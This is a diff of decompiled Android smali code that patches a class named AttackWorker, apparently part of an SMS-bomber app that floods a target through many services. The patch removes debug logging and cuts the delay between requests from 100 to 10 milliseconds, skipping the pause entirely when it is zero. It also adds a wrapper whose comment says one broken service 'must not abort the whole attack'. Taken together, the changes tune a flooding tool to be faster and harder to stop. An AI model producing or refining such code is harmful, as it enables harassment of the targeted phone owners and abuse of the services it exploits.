@@ -296,10 +296,6 @@
 # virtual methods
 .method public final e()Lkq1;
     .locals 52
-    const-string v50, "SMSTEST"
-    const-string v51, "AW start"
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
     move-object/from16 v1, p0
 
     .line 1
@@ -1237,11 +1233,6 @@
     invoke-virtual {v7, v14, v10}, Lb80;->b(ILjava/lang/String;)I
 
     move-result v7
-    const-string v50, "AW-repeats"
-    invoke-static {v7}, Ljava/lang/String;->valueOf(I)Ljava/lang/String;
-    move-result-object v51
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
     .line 96
     iget-object v10, v1, Llq1;->b:Landroidx/work/WorkerParameters;
 
@@ -1268,11 +1259,6 @@
     invoke-static {v10, v12}, Ljava/lang/Math;->min(II)I
 
     move-result v10
-    const-string v50, "AW-chunk"
-    invoke-static {v10}, Ljava/lang/String;->valueOf(I)Ljava/lang/String;
-    move-result-object v51
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
     .line 101
     iget-object v12, v1, Llq1;->b:Landroidx/work/WorkerParameters;
 
@@ -1375,11 +1361,6 @@
     invoke-virtual {v11, v12, v15}, Lb80;->a(Ljava/lang/String;Z)Z
 
     move-result v11
-    const-string v50, "AW-drip"
-    invoke-static {v11}, Ljava/lang/String;->valueOf(I)Ljava/lang/String;
-    move-result-object v51
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
     if-nez v0, :cond_2b
 
     .line 118
@@ -2966,7 +2947,6 @@
 
     const-string v50, "AW exit"
     const-string v51, "drip-return"
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
     return-object v8
 
     :cond_3b
@@ -3532,19 +3512,6 @@
     move/from16 v11, v18
 
     if-ge v8, v11, :cond_4d
-    const-string v50, "SMSTEST"
-    const-string v51, "AW main loop done"
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
-    const-wide v12, -0x537946f727653L
-
-    .line 358
-    invoke-static {v12, v13}, Lg11;->k(J)Ljava/lang/String;
-
-    const-wide v12, -0x5379b6f727653L
-
-    invoke-static {v12, v13}, Lg11;->k(J)Ljava/lang/String;
-
     .line 359
     invoke-static {v9}, Ljava/util/Collections;->shuffle(Ljava/util/List;)V
 
@@ -3683,10 +3650,6 @@
 
     const-wide/16 v3, 0x2
 
-    const-string v50, "AW-await"
-    invoke-static {v0}, Ljava/lang/String;->valueOf(Ljava/lang/Object;)Ljava/lang/String;
-    move-result-object v51
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
     :try_start_7
     invoke-virtual {v0, v3, v4, v2}, Ljava/util/concurrent/CountDownLatch;->await(JLjava/util/concurrent/TimeUnit;)Z
     :try_end_7
@@ -3867,7 +3830,7 @@
 
     move/from16 v18, v4
 
-    invoke-virtual {v8, v11, v0, v3}, Let2;->a(Lc52;Lxp;Lu72;)V
+    invoke-static {v8, v11, v0, v3, v1}, Lcc/bomber/worker/AttackWorker;->safeRun(Let2;Lc52;Lxp;Lu72;Lcc/bomber/worker/AttackWorker;)V
 
     move-object v8, v2
 
@@ -3875,18 +3838,17 @@
 
     .line 394
     iget-wide v2, v9, Lzc;->a:J
-    const-wide/16 v48, 0x64
+    const-wide/16 v48, 0xa
     cmp-long v50, v2, v48
     if-lez v50, :aw_delay_ok
     move-wide/16 v2, v48
     :aw_delay_ok
-    const-string v50, "AW-sleep"
-    invoke-static {v2, v3}, Ljava/lang/String;->valueOf(J)Ljava/lang/String;
-    move-result-object v51
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
+    const-wide/16 v48, 0x0
+    cmp-long v50, v2, v48
+    if-lez v50, :aw_delay_skip
     .line 395
     invoke-static {v2, v3}, Ljava/lang/Thread;->sleep(J)V
+    :aw_delay_skip
     :try_end_8
     .catchall {:try_start_8 .. :try_end_8} :catchall_1
 
@@ -3964,7 +3926,11 @@
 
     if-eqz v0, :cond_4e
 
-    invoke-virtual {v0}, Ljava/util/concurrent/CountDownLatch;->await()V
+    sget-object v5, Ljava/util/concurrent/TimeUnit;->SECONDS:Ljava/util/concurrent/TimeUnit;
+
+    const-wide/16 v2, 0x2
+
+    invoke-virtual {v0, v2, v3, v5}, Ljava/util/concurrent/CountDownLatch;->await(JLjava/util/concurrent/TimeUnit;)Z
     :try_end_9
     .catchall {:try_start_9 .. :try_end_9} :catchall_4
 
@@ -3979,30 +3945,10 @@
 
     :cond_4e
     :goto_35
-    const-wide v2, -0x537aa6f727653L
-
-    .line 399
-    invoke-static {v2, v3}, Lg11;->k(J)Ljava/lang/String;
-
-    const-wide v2, -0x537b16f727653L
-
-    invoke-static {v2, v3}, Lg11;->k(J)Ljava/lang/String;
-
-    invoke-virtual {v4}, Lu72;->toString()Ljava/lang/String;
-
-    .line 400
-    const-string v50, "SMSTEST"
-    const-string v51, "AW return success"
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
     new-instance v0, Ljq1;
 
     invoke-direct {v0}, Ljq1;-><init>()V
 
-    const-wide v2, -0x537c06f727653L
-
-    .line 401
-    invoke-static {v2, v3}, Lg11;->k(J)Ljava/lang/String;
     :try_end_a
     .catchall {:try_start_a .. :try_end_a} :catchall_1
 
@@ -4053,6 +3999,30 @@
     const-string v50, "AW exit"
     invoke-virtual {v0}, Ljava/lang/Object;->toString()Ljava/lang/String;
     move-result-object v51
-    invoke-static/range {v50 .. v51}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
     throw v0
+.end method
+
+.method private static safeRun(Let2;Lc52;Lxp;Lu72;Lcc/bomber/worker/AttackWorker;)V
+    .locals 1
+
+    :try_start_safe
+    invoke-virtual {p0, p1, p2, p3}, Let2;->a(Lc52;Lxp;Lu72;)V
+    :try_end_safe
+    .catchall {:try_start_safe .. :try_end_safe} :catch_safe
+
+    return-void
+
+    :catch_safe
+    move-exception p0
+
+    # One broken service must not abort the whole attack.
+    # Release its latch slot so the chunk wait cannot hang.
+    iget-object p0, p4, Lcc/bomber/worker/AttackWorker;->e:Ljava/util/concurrent/CountDownLatch;
+
+    if-eqz p0, :safe_done
+
+    invoke-virtual {p0}, Ljava/util/concurrent/CountDownLatch;->countDown()V
+
+    :safe_done
+    return-void
 .end method
